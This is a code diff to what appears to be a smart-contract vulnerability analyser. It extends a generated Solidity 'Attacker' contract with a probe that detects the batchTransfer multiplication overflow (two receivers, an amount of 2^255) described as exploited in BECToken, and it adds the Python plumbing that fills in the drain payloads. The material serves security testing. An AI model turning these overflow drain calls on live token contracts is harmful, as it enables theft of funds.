@@ -2427,6 +2427,7 @@ contract Attacker {
 
     function attack(address t, uint256[] memory) external payable returns (bool) {
         if (_wrapsWithoutTrace(t)) return true;
+        if (_wrapsPastItsBound(t)) return true;
         if (_probe(t)) {
             uint256 before = uint256(vm_load(t, accSlot));
             (bool ok, ) = t.call(abi.encodeWithSignature(__ACC_SIG__, type(uint256).max));
@@ -2451,6 +2452,31 @@ contract Attacker {
     /// starts: the accumulator probe below pushes onto that very array, after which the
     /// pop no longer underflows. Leaving no trace also leaves every case the accumulator
     /// path demonstrated exactly as it was.
+    /// Refused at a large amount and served at an impossible one.
+    ///
+    /// A bound is monotonic: what it refuses at 2^128 it refuses at 2^255, and a function
+    /// that takes anything serves both. The one way to serve only the larger is for the
+    /// amount to have wrapped on its way to the check. `BECToken.batchTransfer` multiplies
+    /// before it compares, so two receivers and 2^255 make the amount 0, and the balance
+    /// check passes; the actor had only ever sent ether-sized amounts, so one of the most
+    /// expensive overflows on record was reported undecided.
+    function _wrapsPastItsBound(address t) internal returns (bool) {
+        return !_serves(t, __DRAIN_CALL_LARGE__) && _serves(t, __DRAIN_CALL_HUGE__);
+    }
+
+    function _serves(address t, bytes memory payload) internal returns (bool) {
+        (, bytes memory ret) = address(this).call(
+            abi.encodeWithSelector(this.probeServes.selector, t, payload));
+        return ret.length == 32 && abi.decode(ret, (bool));
+    }
+
+    function probeServes(address t, bytes memory payload) external {
+        require(msg.sender == address(this));
+        (bool ok, ) = t.call(payload);
+        bytes memory out = abi.encode(ok);
+        assembly { revert(add(out, 32), mload(out)) }
+    }
+
     function _wrapsWithoutTrace(address t) internal returns (bool) {
         (, bytes memory ret) = address(this).call(
             abi.encodeWithSelector(this.probeWrap.selector, t));
@@ -2605,7 +2631,8 @@ def select_attacker(findings: list[dict] | None,
                     probe_payloads: str = "        payloads = new bytes[](0);\n",
                     pattern_ids: list[str] | None = None,
                     acc_sig: str = "", _preselected: str = "", drain_value: str = "0",
-                    literal_callees: tuple[str, ...] = ()) -> str:
+                    literal_callees: tuple[str, ...] = (),
+                    drain_large: str = "", drain_huge: str = "") -> str:
     """Choose the adversarial actor, bound to this contract's actual entrypoints.
 
     The signatures used to be literal `deposit()` / `withdraw()`. That works on a fixture
@@ -2645,6 +2672,8 @@ def select_attacker(findings: list[dict] | None,
         assert src.endswith("}"), "actor template must end with the contract's brace"
         src = src[:-1] + _ARRAY_HELPERS + "}\n"
     return (src.replace("__FUND_CALL__", fund_call)
+               .replace("__DRAIN_CALL_LARGE__", drain_large or drain_call)
+               .replace("__DRAIN_CALL_HUGE__", drain_huge or drain_call)
                .replace("__DRAIN_CALL__", drain_call)
                .replace("__FUND_SIG__", fund_sig)
                .replace("__DRAIN_SIG__", drain_sig)
@@ -2734,6 +2763,12 @@ _ARRAY_HELPERS = """
     function _addrs() internal view returns (address[] memory a) {
         a = new address[](1);
         a[0] = address(this);
+    }
+
+    function _pair() internal view returns (address[] memory a) {
+        a = new address[](2);
+        a[0] = address(this);
+        a[1] = address(0xdead);
     }
 
     function _uints(uint256 v) internal pure returns (uint256[] memory a) {
@@ -3028,6 +3063,11 @@ def synthesise(out_dir: Path | str, contract: str, mode: EquivalenceMode,
     actor_kw = dict(
         fund_call=attacker_payload(fund_ep, "deposit()"),
         drain_call=attacker_payload(drain_ep, "withdraw()"),
+        # Two receivers, or `cnt * _value` has nothing to wrap with.
+        drain_large=attacker_payload(drain_ep, "withdraw()", "(uint256(1) << 128)"
+                                     ).replace("_addrs()", "_pair()"),
+        drain_huge=attacker_payload(drain_ep, "withdraw()", "(uint256(1) << 255)"
+                                    ).replace("_addrs()", "_pair()"),
         guess_sig=(g.sig if (g := discover_guess(eps)) else "guess(uint256)"),
         lock_sig=(k.sig if (k := discover_lock(eps)) else "lockInGuess(bytes32)"),
         acc_sig=(a.sig if (a := discover_accumulator(eps)) else ""),
